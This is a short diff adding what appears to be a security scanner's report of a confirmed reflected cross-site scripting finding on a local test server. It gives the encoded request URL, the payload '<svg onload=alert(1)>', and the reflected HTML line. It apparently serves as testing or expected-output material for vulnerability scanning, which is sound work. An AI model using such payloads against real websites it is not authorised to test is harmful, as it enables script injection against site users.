@@ -1,0 +1,5 @@
+[POC][V][GET][inHTML] http://127.0.0.1:8004/search?q=%3Csvg%20onload%3Dalert%281%29%20class%3Ddlxe7dce0bb%3E
+  ├── Issue: XSS payload DOM object identified
+  ├── Payload: <svg onload=alert(1) class=dlxe7dce0bb>
+  ├── L6: <p id="result"><svg onload=alert(1) class=dlxe7dce0bb></p>
+  └── Confidence: high
